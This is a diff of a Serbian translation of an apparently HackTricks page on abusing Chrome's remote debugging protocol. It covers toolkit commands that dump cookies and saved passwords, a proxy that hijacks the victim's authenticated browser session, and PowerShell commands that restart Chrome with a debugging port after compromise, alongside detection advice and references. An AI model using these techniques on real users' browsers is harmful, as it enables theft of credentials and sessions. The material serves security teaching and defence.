 pip install -e .
@@ -236,19 +236,19 @@ cdptk saved-passwords list --cdp-endpoint http://127.0.0.1:9222
 cdptk extensions list --cdp-endpoint http://127.0.0.1:9222
 ```
 
-`discover`, `tabs list`, `cookies dump` i `tabs screenshot` uglavnom su omotači oko `/json/version`, liste ciljnih stranica, `Storage.getCookies` i `Page.captureScreenshot`. Za istoriju, obeleživače, ekstenzije i metapodatke o lozinkama potrebna je privremena WebUI ciljna stranica `chrome://`/`edge://`: alat čeka da se stranica prikaže, pregleda njen model ili DOM, prikuplja rezultat i zatvara ciljnu stranicu.<sup>[[17]](#references)[[18]](#references)</sup>
+`discover`, `tabs list`, `cookies dump` и `tabs screenshot` су углавном омотачи око `/json/version`, листе циљева, `Storage.getCookies` и `Page.captureScreenshot`. За историју, обележиваче, проширења и метаподатке лозинки потребан је привремени WebUI циљ `chrome://`/`edge://`: алат сачека да се површина прикаже, прегледа њен модел или DOM, прикупи резултат, и затвори циљ.<sup>[[17]](#references)[[18]](#references)</sup>
 
-`saved-passwords dump` ide korak dalje: otvara stvarni izvor sačavljene prijave, fokusira polje za akreditive, bira predlog izvornog automatskog popunjavanja pomoću CDP ulaznih događaja i čita popunjene vrednosti. Izvor/port/putanja moraju se tačno poklapati sa domenom sačuvane lozinke; vidljivi režim je pouzdan podrazumevani izbor zato što je iskačući prozor sa predlozima izvorni UI pregledača.<sup>[[17]](#references)[[18]](#references)</sup>
+`saved-passwords dump` иде корак даље: отвара стварно извориште сачуваних пријава, поставља фокус на поље за акредитив, бира изворни предлог за аутоматско попуњавање помоћу CDP улазних догађаја и чита попуњене вредности. Poreklo/port/putanja moraju se u velikoj meri podudarati sa domenom sačuvane lozinke; vidljivi režim je pouzdan podrazumevani izbor jer je iskačući prozor sa predlozima izvorni deo korisničkog interfejsa pregledača.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Za interakciju uživo, `browser-takeover screencast` strimuje kadrove i šalje ulaz stvarnoj ciljnoj stranici (uključujući režime rada u pozadini ili van ekrana). `browser-takeover proxy` umesto toga lokalno prihvata HTTP i HTTPS `CONNECT` zahteve i šalje uzvodne zahteve kroz skrivene Chrome ciljne stranice, a kada skrivene ciljne stranice nisu dostupne, koristi kartice u pozadini; time se čuva mrežni/autentifikacioni kontekst žrtve, ali je postupak manje veran za složene klijentske aplikacije jer pregledač operatera prikazuje vraćeni sadržaj.<sup>[[17]](#references)[[18]](#references)</sup>
+Za interakciju uživo, `browser-takeover screencast` prenosi kadrove i šalje ulazne podatke stvarnoj meti (uključujući pozadinske režime ili režime van ekrana). `browser-takeover proxy` umesto toga lokalno prihvata HTTP i HTTPS `CONNECT` zahteve i šalje uzvodne zahteve preko skrivenih Chrome meta, a kada skrivene mete nisu dostupne, koristi kartice u pozadini; time se čuvaju mrežni/autentifikacioni kontekst žrtve, ali je postupak manje veran za složene klijentske aplikacije jer pregledač operatera prikazuje vraćeni sadržaj.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Za detekciju se nemojte oslanjati samo na telemetriju komandne linije `--remote-debugging-*`: korelišite i neuobičajene ručke i memorijske operacije povezane sa procesima pregledača (`PROCESS_VM_OPERATION`, `PROCESS_VM_WRITE`, kreiranje niti), DLL injection i neočekivane loopback listening sockets koje koriste Chrome/Edge.<sup>[[15]](#references)</sup>
+Pri otkrivanju nemojte se oslanjati samo na telemetriju komandne linije `--remote-debugging-*`: povežite je i sa neobičnim ručicama i memorijskim operacijama nad procesima pregledača (`PROCESS_VM_OPERATION`, `PROCESS_VM_WRITE`, kreiranje niti), ubacivanjem DLL-ova i neočekivanim lokalnim priključnim utičnicama za osluškivanje u vlasništvu Chrome-a/Edge-a.<sup>[[15]](#references)</sup>
 
-### Post-Exploitation
+### <span class="translation-source-anchor" id="post-exploitation"></span>Nakon eksploatacije
 
-U stvarnom okruženju, **nakon kompromitovanja** korisničkog računara na kom se koristi pregledač zasnovan na Chromium-u, istorijska tehnika bila je ponovno pokretanje pregledača sa omogućenim debugging-om i prosleđivanje loopback porta. To može izložiti stanje pregledanja žrtve na proizvodima/verzijama koje još prihvataju izabrani profil, ali Chrome 136+ to neće dozvoliti za podrazumevani direktorijum podataka.<sup>[[7]](#references)[[14]](#references)</sup>
+U stvarnom okruženju, **nakon kompromitovanja** korisničkog računara koji koristi pregledač zasnovan na Chromium-u, istorijski se primenjivala tehnika ponovnog pokretanja pregledača sa uključenim otklanjanjem grešaka i prosleđivanja lokalnog porta. Time se može izložiti stanje pregledanja žrtve u proizvodima/verzijama koje još uvek prihvataju izabrani profil, ali Chrome 136+ to neće dozvoliti u podrazumevanom direktorijumu podataka.<sup>[[7]](#references)[[14]](#references)</sup>
 
-Izvorna komanda za ponovno pokretanje navedena je ispod za starije ciljeve/verzije. Druga komanda je podržani oblik za aktuelni Chrome, ali ona kreira izolovani profil umesto da ponovo otvori uobičajeno autentifikovano stanje žrtve.<sup>[[7]](#references)[[14]](#references)</sup>
+Izvorna komanda za ponovno pokretanje prikazana je u nastavku za starije/verzijski specifične mete. Druga komanda je podržani način za aktuelni Chrome, ali kreira izolovani profil umesto da ponovo otvori uobičajeno, autentifikovano stanje žrtve.<sup>[[7]](#references)[[14]](#references)</sup>
 
 ```powershell
 # Historical: verify whether the target actually honors it
@@ -258,28 +258,28 @@ Start-Process "Chrome" "--remote-debugging-port=9222 --restore-last-session"
 Start-Process "Chrome" "--remote-debugging-port=9222 --user-data-dir=$env:TEMP\chrome-cdp"
 ```
 
-Za macOS-specifične Chromium tehnike ponovnog pokretanja, proširenja i CDP-a, pogledajte [macOS Chromium Injection](../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md).
+Za tehnike ponovnog pokretanja Chromium-a, proširenja i CDP-a specifične za macOS pogledajte [Ubacivanje koda u Chromium na macOS-u](../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md).
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [HackTheBox - Multimaster (IppSec)](https://www.youtube.com/watch?v=iwR746pfTEc&t=6345s)
-- [2] [taviso/cefdebug - alat za pregled i eksploataciju CEF/Chromium debugger-a](https://github.com/taviso/cefdebug)
-- [3] [CVE-2019-1414: Remote Code Execution u Visual Studio Code-u preko Chrome DevTools Debugger-a](https://iwantmore.pizza/posts/cve-2019-1414.html)
-- [4] [Vodič za debugging Node.js-a - Prvi koraci](https://nodejs.org/learn/getting-started/debugging)
-- [5] [Chrome DevTools Protocol](https://chromedevtools.github.io/devtools-protocol/)
-- [6] [corCTF 2021 Writeup - saasme (Larry Yuan)](https://larry.science/post/corctf-2021/#saasme-2-solves)
-- [7] [Post-Exploitation: Zloupotreba Chrome-ove funkcije za debugging radi daljinskog posmatranja i kontrole sesija pregledanja](https://embracethered.com/blog/posts/2020/chrome-spy-remote-control/)
-- [8] [CVE-2021-38112: Remote Code Execution u AWS WorkSpaces-u](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/)
-- [9] [Obraćaš li se meni? - WebDriver RCE preko DNS Rebinding-a i CDP-a (STAR Labs)](https://starlabs.sg/blog/2021/04-you-talking-to-me/)
-- [10] [Counter Webdriver - Od bota do RCE-a](https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148)
-- [11] [Google Project Zero Issue 773 (Chromium bug tracker)](https://bugs.chromium.org/p/project-zero/issues/detail?id=773)
-- [12] [Google Project Zero Issue 1742 (Chromium bug tracker)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1742)
-- [13] [Google Project Zero Issue 1944 (Chromium bug tracker)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1944)
-- [14] [Promene u prekidačima za remote debugging radi poboljšanja bezbednosti - Chrome for Developers](https://developer.chrome.com/blog/remote-debugging-port)
-- [15] [Ubacivanje CDP-a u pokrenuti Edge Browser: detaljan pregled instrumentacije browser-a u runtime-u](https://deathflamingo.com/blog/cdp_enabler/)
+- [1] [HackTheBox – Multimaster (IppSec)](https://www.youtube.com/watch?v=iwR746pfTEc&t=6345s)
+- [2] [taviso/cefdebug – alat za inspekciju i iskorišćavanje CEF/Chromium otklanjanja grešaka](https://github.com/taviso/cefdebug)
+- [3] [CVE-2019-1414: daljinsko izvršavanje koda u Visual Studio Code-u preko Chrome DevTools Debugger-a](https://iwantmore.pizza/posts/cve-2019-1414.html)
+- [4] [Vodič za otklanjanje grešaka u Node.js-u – Početak](https://nodejs.org/learn/getting-started/debugging)
+- [5] [Protokol Chrome DevTools](https://chromedevtools.github.io/devtools-protocol/)
+- [6] [corCTF 2021 – prikaz rešenja: saasme (Larry Yuan)](https://larry.science/post/corctf-2021/#saasme-2-solves)
+- [7] [Nakon eksploatacije: zloupotreba Chrome-ove funkcije za otklanjanje grešaka radi daljinskog posmatranja i upravljanja sesijama pregledanja](https://embracethered.com/blog/posts/2020/chrome-spy-remote-control/)
+- [8] [CVE-2021-38112: daljinsko izvršavanje koda u AWS WorkSpaces-u](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/)
+- [9] [Pričaš li sa mnom? – daljinsko izvršavanje koda preko WebDriver-a uz DNS ponovno povezivanje i CDP (STAR Labs)](https://starlabs.sg/blog/2021/04-you-talking-to-me/)
+- [10] [Counter Webdriver – od bota do daljinskog izvršavanja koda](https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148)
+- [11] [Google Project Zero, prijava 773 (praćenje grešaka u Chromium-u)](https://bugs.chromium.org/p/project-zero/issues/detail?id=773)
+- [12] [Google Project Zero, prijava 1742 (praćenje grešaka u Chromium-u)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1742)
+- [13] [Google Project Zero, prijava 1944 (praćenje grešaka u Chromium-u)](https://bugs.chromium.org/p/project-zero/issues/detail?id=1944)
+- [14] [Promene prekidača za daljinsko otklanjanje grešaka radi poboljšanja bezbednosti - Chrome za programere](https://developer.chrome.com/blog/remote-debugging-port)
+- [15] [Ubacivanje CDP-a u pokrenuti pregledač Edge: detaljan uvid u instrumentaciju pregledača tokom rada](https://deathflamingo.com/blog/cdp_enabler/)
 - [16] [kingofthenops/CDP-Enable-BOF](https://github.com/kingofthenops/CDP-Enable-BOF)
 - [17] [kingofthenops/CDP-toolkit](https://github.com/kingofthenops/CDP-toolkit)
-- [18] [SpecterOps - Povratak Cookie Monster-a](https://specterops.io/blog/2026/08/13/chrome-devtools-protocol-cookie-theft/)
+- [18] [SpecterOps - Povratak čudovišta iz kolačića](https://specterops.io/blog/2026/08/13/chrome-devtools-protocol-cookie-theft/)
 {{#include ../../banners/hacktricks-training.md}}
